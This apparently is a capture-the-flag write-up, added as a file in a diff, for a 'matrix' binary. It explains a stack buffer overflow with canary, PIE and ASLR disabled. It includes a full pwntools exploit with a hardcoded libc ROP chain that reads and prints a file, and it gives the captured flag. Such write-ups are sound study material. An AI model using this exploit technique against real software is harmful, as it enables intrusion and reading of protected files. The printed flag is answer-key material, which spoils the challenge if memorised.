@@ -1,0 +1,92 @@
+# Bonus04 — Matrix (Plain Buffer Overflow, No Canary/PIE, ROP)
+
+## 1. Vulnerability & Binary Analysis
+
+The `matrix` binary contains a straightforward **Stack Buffer Overflow**, but this time with almost every mitigation turned off:
+
+* **No Canary:** The stack-smashing protector is disabled, so there is no canary value to leak or bypass before overwriting the saved RIP.
+* **No PIE & ASLR Disabled:** Both the binary and `libc` load at static addresses (`libc` at `0x7ffff7c00000`), so all addresses — binary or `libc` — can be hardcoded directly.
+* **NX Enabled:** The stack is still non-executable, so shellcode on the stack isn't an option; execution still has to be redirected through existing code via ROP.
+
+Because there's no canary and no PIE to work around, this is the simplest exploitation case of the series: a single, direct overflow straight into a ROP chain.
+
+## 2. Exploitation Strategy (Direct Overflow + ROP)
+
+With no canary to leak and no address randomization to defeat, the exploit skips straight to building the payload:
+
+1. **Overflow to the saved RIP:** The buffer overflow reaches the saved return address after exactly **120 bytes** of padding — no canary or saved-RBP leak/replay step is needed since those protections are absent.
+2. **Execute the ROP chain:** The chain is built entirely from hardcoded `libc` gadgets (`base + offset`) since ASLR is disabled, and runs the same four-stage sequence used in the earlier canary-protected levels:
+   1. **`read(0, 0x404010, 23)`** — read the target file path into a fixed, writable address.
+   2. **`open(0x404010, O_RDONLY)`** — open the file, returning a file descriptor.
+   3. **`read(fd, 0x404030, 32)`** — read the file's contents (the flag) into a second fixed buffer.
+   4. **`write(1, 0x404030, 32)`** — write the flag to standard output.
+
+## 3. Exploit Script
+
+```python
+from pwn import *
+
+context.terminal=["tmux","new-window"]
+
+p=process('./matrix')
+
+
+p.recv()
+base=0x7ffff7c00000
+payload = 120*b'a'
+
+payload+= p64(base+0x00000000001a13b4)
+payload+=p64(23)
+payload+=p64(base+0x000000000010c08d)
+payload+=p64(0)
+payload+=p64(base+ 0x0000000000110b7d)
+payload+=p64(0x404010)
+payload+=p64(base+0x00000000000dd337)
+payload+=p64(0)
+payload+=p64(base+0x0000000000099096)
+
+payload+=p64(base+0x000000000010c08d)
+payload+=p64(0x404010)
+payload+=p64(base+ 0x0000000000110b7d)
+payload+=p64(0)
+payload+=p64(base+0x00000000000dd337)
+payload+=p64(2)
+payload+=p64(base+0x0000000000099096)
+
+
+
+payload+= p64(base+0x00000000001a13b4)
+payload+=p64(32)
+payload+=p64(base+0x000000000010c08d)
+payload+=p64(3)
+payload+=p64(base+ 0x0000000000110b7d)
+payload+=p64(0x404030)
+payload+=p64(base+0x00000000000dd337)
+payload+=p64(0)
+payload+=p64(base+0x0000000000099096)
+
+
+payload+=p64(base+0x000000000010c08d)
+payload+=p64(1)
+payload+=p64(base+0x00000000000dd337)
+payload+=p64(1)
+payload+=p64(base+0x0000000000099096)
+#gdb.attach(p,gdbscript='''b *handle_command+788''')
+
+p.sendline(payload)
+
+p.interactive()
+```
+
+### Payload Breakdown
+
+| Offset | Content | Purpose |
+|---|---|---|
+| `0x00` – `0x77` (120 bytes) | `b'a' * 120` | Padding to overwrite directly up to the saved return address — no canary or saved-RBP in between, since both protections are disabled |
+| remainder | ROP chain (`libc` gadgets, all `base + offset`) | Four-stage `read` → `open` → `read` → `write` sequence using fixed writable addresses `0x404010` and `0x404030`, safe to hardcode since ASLR/PIE are both off |
+
+## 4. Flag Retrieval
+
+With no canary to leak and no address randomization to defeat, the overflow lands directly on the saved RIP, and the hardcoded ROP chain opens and reads the target password file, writing it straight to standard output.
+
+**Flag Captured:** `d2wlrk7cuuruus7iwfayjdjaiwagj7dl`
